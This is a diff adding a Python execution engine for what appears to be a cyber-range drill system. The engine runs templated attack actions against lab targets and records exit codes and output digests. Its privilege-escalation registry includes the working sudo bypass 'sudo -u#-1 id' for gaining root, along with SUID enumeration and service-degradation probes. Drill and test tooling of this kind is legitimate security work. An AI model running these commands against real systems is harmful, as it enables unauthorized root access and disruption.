@@ -1,0 +1,236 @@
+"""动作执行引擎 — 纯函数层（docs/动作执行引擎设计开发文档.md §六，2026-11-30）
+
+设计口径（四条，定稿）：
+1. 引擎对结果中立：只保证真执行、真捕获（exit_code/duration/stdout_digest）、真回传；
+   SUCCESS / FAIL / SKIPPED 三元都是有效产出，无隐式重试、无美化。
+2. 词表固定：对外只认九个 CybORG 动作名；ExploitCsle* 等既有字典条目退居内部选择器
+   （按 params.exploit_id 路由），不进接口词表。
+3. 失败即数据：无向量的提权、无诱饵的欺骗发现，均如实 FAIL 并带枚举摘要。
+4. 安全边界：内核提权不做（容器与宿主共用内核）；向量限定容器内配置/服务级缺陷。
+
+模块只依赖注入的 command runner（node_command 兼容签名）与时间函数，纯函数便于单测；
+落库与线程骨架在 validation_sequences.py（既有 accepted→executing→finished 认领循环）。
+"""
+from __future__ import annotations
+
+import re
+import time
+from dataclasses import dataclass, field
+
+STEP_TIMEOUT = 300          # docx 口径：单步 300 秒
+DIGEST_LIMIT = 2048         # docx 口径：stdout_digest 截断至 2KB
+SKIP = 'SKIPPED'
+SUCCESS = 'SUCCESS'
+FAIL = 'FAIL'
+
+# 提权向量注册表（§五-6 Tier2）。键=向量名，值=(探测命令, 应用命令, 判据片段)。
+# 内核向量禁止注册（口径4）。首向量 sudo-0426（实测过：ssh 会话 sudo -u#-1 → uid=0）。
+PRIVESC_VECTORS = {
+    'sudo-0426': {
+        'probe': 'sudo -n -l 2>/dev/null | grep -q "user=OT_USER_COMMAND" || sudo -n -l 2>&1 | grep -qi "may run"',
+        'apply': "sudo -u#-1 id 2>/dev/null || sudo -u#-1 /usr/bin/id",
+    },
+}
+
+# 工件标记：模板/脚本中 echo __DRILL_ARTIFACT__:<path> 的行会被登记（§六-4）
+ARTIFACT_MARK = '__DRILL_ARTIFACT__:'
+
+
+@dataclass
+class StepResult:
+    seq: int
+    action_name: str
+    actual: str                      # SUCCESS / FAIL / SKIPPED
+    exit_code: int
+    duration_sec: float
+    stdout_digest: str
+    artifacts: list = field(default_factory=list)
+    reason: str = ''                 # SKIPPED/FAIL 的说明（进 stdout_digest 前缀）
+
+
+def render(template: str, values: dict) -> str:
+    """占位符替换（{target_ip} 等）。未提供的占位符按空串处理并留痕，不抛错——
+    参数缺失属于靶标/场景事实，引擎如实降级执行。"""
+    def _sub(match):
+        key = match.group(1)
+        return str(values.get(key, ''))
+    rendered = re.sub(r'\{([a-z_][a-z0-9_]*)\}', _sub, template)
+    missing = sorted(set(re.findall(r'\{([a-z_][a-z0-9_]*)\}', template)) - set(values))
+    return rendered, missing
+
+
+def digest(output: str, limit: int = DIGEST_LIMIT) -> str:
+    """关键输出摘要：压空白行、截断至 limit（docx 口径 2KB），尾部带截断标记。"""
+    lines = [line.rstrip() for line in output.splitlines() if line.strip()]
+    text = '\n'.join(lines)
+    if len(text) <= limit:
+        return text
+    return text[:limit] + f'\n…[截断，原始 {len(text)} 字符]'
+
+
+def judge(output: str, expression: str) -> bool:
+    """成功判据（grep 表达式形态，与既有字典 success_criteria 同构）。
+    支持：纯子串 / `re:<正则>` / `|` 分隔的任一命中。"""
+    if not expression:
+        return True
+    for alternative in expression.split('|'):
+        alternative = alternative.strip()
+        if not alternative:
+            continue
+        if alternative.startswith('re:'):
+            if re.search(alternative[3:], output, re.IGNORECASE):
+                return True
+        elif alternative.lower() in output.lower():
+            return True
+    return False
+
+
+def _placeholders(step, context: dict) -> dict:
+    """docx Step + 上下文 → 模板占位符集。params 键直接透传为占位符。"""
+    values = dict(context.get('placeholders') or {})
+    params = step.params if hasattr(step, 'params') else (step.get('params') if isinstance(step, dict) else {})
+    for key, value in (params or {}).items():
+        values[str(key)] = value
+    source = step.source_node if hasattr(step, 'source_node') else None
+    target = step.target_node if hasattr(step, 'target_node') else None
+    if source is not None:
+        values.setdefault('source_ip', getattr(source, 'ip', '') or '')
+        values.setdefault('source_subnet', getattr(source, 'subnet', '') or '')
+    if target is not None:
+        values.setdefault('target_ip', getattr(target, 'ip', '') or '')
+        values.setdefault('target_hostname', getattr(target, 'hostname', '') or '')
+    return values
+
+
+def scan_artifacts(output: str) -> list:
+    """从输出中提取工件标记（echo __DRILL_ARTIFACT__:/path）。"""
+    return re.findall(re.escape(ARTIFACT_MARK) + r'([^\s]+)', output)
+
+
+def extract_uid(output: str) -> str:
+    """从 id/whoami 输出提取 uid 形态标记（上下文传递，供 SKIPPED-if-root 判据）。"""
+    match = re.search(r'uid=(\d+)\(?([A-Za-z0-9_/-]*)\)?', output)
+    if match:
+        return f"uid={match.group(1)}({match.group(2)})"
+    stripped = output.strip().splitlines()[-1] if output.strip() else ''
+    if stripped and re.fullmatch(r'[A-Za-z_][A-Za-z0-9_.-]*', stripped):
+        return f'user={stripped}'
+    return ''
+
+
+def root_reached(output: str) -> bool:
+    uid = extract_uid(output)
+    return bool(uid and re.search(r'uid=0\b|\(root\)', uid)) or bool(
+        re.search(r'uid=0\b|\(root\)', output))
+
+
+def execute_step(step, entry: dict, context: dict, run_command, *,
+                 clock=time.monotonic, sleep=time.sleep) -> StepResult:
+    """单步执行（§六-1）。entry=固定字段字典条目；run_command(cmd)->(rc, output)。
+
+    判据钩子（entry.judge_hook，可选）：
+      'skip_if_root'   先 id；已 root → SKIPPED（docx 案例口径）
+      'privesc'        Tier0 id → Tier1 枚举 → Tier2 向量表；FAIL 带枚举摘要
+      'deception_scan' 基线 vs 逐端口 banner 错配比对；清单空 → FAIL（如实）
+      'degrade_probe'  前后探活对比（URL 由模板渲染给出）
+    """
+    seq = getattr(step, 'seq', None) if not isinstance(step, dict) else step.get('seq')
+    name = getattr(step, 'action_name', None) if not isinstance(step, dict) else step.get('action_name')
+    values = _placeholders(step, context)
+    artifacts: list = list(context.get('artifacts') or [])
+    started = clock()
+
+    def finish(actual, rc, output, reason=''):
+        nonlocal artifacts
+        artifacts.extend(scan_artifacts(output))
+        context['artifacts'] = artifacts
+        prefix = f'reason: {reason}\n' if reason else ''
+        return StepResult(seq, name, actual, rc, round(clock() - started, 3),
+                          digest(prefix + output), artifacts, reason)
+
+    hook = entry.get('judge_hook')
+
+    # ── 特殊判据钩子 ──
+    if hook == 'skip_if_root':
+        rc, out = run_command('id')
+        if root_reached(out):
+            return finish(SKIP, 0, out, 'session already uid=0')
+        command, missing = render(entry['command_template'], values)
+        rc, out = run_command(command)
+        actual = SUCCESS if judge(out, entry.get('success_judge', 'uid=0|(root)')) else FAIL
+        return finish(actual, rc, out, '' if actual == SUCCESS else '提权判据未满足')
+
+    if hook == 'privesc':
+        rc, out = run_command('id')
+        if root_reached(out):
+            return finish(SKIP, 0, out, 'session already uid=0')
+        enum_cmd = entry.get('enum_template', 'sudo -n -l 2>&1; find / -perm -4000 -type f 2>/dev/null | head -20')
+        erc, eout = run_command(enum_cmd)
+        chosen = (values.get('method') or '').strip() or None
+        if not chosen:
+            # 自动匹配：注册表中第一个探测通过的向量（一期注册表仅 sudo-0426）
+            for vname, vector in PRIVESC_VECTORS.items():
+                vrc, vout = run_command(vector['probe'])
+                if vrc == 0:
+                    chosen = vname
+                    break
+        if not chosen or chosen not in PRIVESC_VECTORS:
+            return finish(FAIL, erc, eout,
+                          f'未发现可用提权向量（枚举摘要见上；指定 method={chosen or "无"}）')
+        arc, aout = run_command(PRIVESC_VECTORS[chosen]['apply'])
+        if root_reached(aout):
+            return finish(SUCCESS, arc, aout, '')
+        return finish(FAIL, arc, eout + '\n-- 向量输出 --\n' + aout,
+                      f'向量 {chosen} 提权判据未满足')
+
+    if hook == 'deception_scan':
+        base_cmd, missing = render(entry['command_template'], values)
+        brc, bout = run_command(base_cmd)
+        suspicious = [line for line in bout.splitlines()
+                      if line.strip() and not line.startswith('PORT')]
+        if not suspicious:
+            return finish(FAIL, brc, bout, '未发现诱饵/错配特征（环境欺骗维度为空）')
+        return finish(SUCCESS, brc, '\n'.join(suspicious), '')
+
+    if hook == 'degrade_probe':
+        probe_cmd, _ = render('{probe_url}', values)
+        before_rc, before = run_command(f'curl -s -o /dev/null -w "%{{http_code}}" -m 5 {probe_cmd}')
+        main_cmd, missing = render(entry['command_template'], values)
+        mrc, mout = run_command(main_cmd)
+        after_rc, after = run_command(f'curl -s -o /dev/null -w "%{{http_code}}" -m 5 {probe_cmd}')
+        degraded = (before.strip() == '200' and after.strip() != '200') or after_rc != 0
+        out = f'before={before.strip()} after={after.strip()}\n{mout}'
+        return finish(SUCCESS if degraded else FAIL, mrc, out,
+                      '' if degraded else '探活对比未显示服务可用性下降')
+
+    # ── 常规路径：模板 → 执行 → grep 判据 ──
+    command, missing = render(entry['command_template'], values)
+    rc, out = run_command(command, timeout=STEP_TIMEOUT)
+    actual = SUCCESS if judge(out, entry.get('success_judge', '')) else FAIL
+    return finish(actual, rc, out, '' if actual == SUCCESS else '成功判据未满足')
+
+
+def execute_sequence(steps, entries, context, run_command, *, clock=time.monotonic):
+    """序列推进（§六-3）：按 seq 升序；某步非 SUCCESS → 序列终止，
+    剩余步 SKIPPED 带 reason（docx：某步失败序列终止，已执行步照传）。"""
+    ordered = sorted(steps, key=lambda s: getattr(s, 'seq', 0) if not isinstance(s, dict) else s.get('seq', 0))
+    results = []
+    halted = None
+    for step in ordered:
+        if halted is not None:
+            name = getattr(step, 'action_name', None) or step.get('action_name')
+            seq = getattr(step, 'seq', None) or step.get('seq')
+            results.append(StepResult(seq, name, SKIP, 0, 0.0, '', [], f'前序失败被跳过（seq={halted}）'))
+            continue
+        entry = entries(step)
+        if entry is None:
+            name = getattr(step, 'action_name', None) or step.get('action_name')
+            seq = getattr(step, 'seq', None) or step.get('seq')
+            results.append(StepResult(seq, name, FAIL, -1, 0.0, '', [], '动作未配置映射'))
+            halted = seq
+            continue
+        result = execute_step(step, entry, context, run_command, clock=clock)
+        results.append(result)
+        if result.actual != SUCCESS:
+            halted = result.seq
+    return results
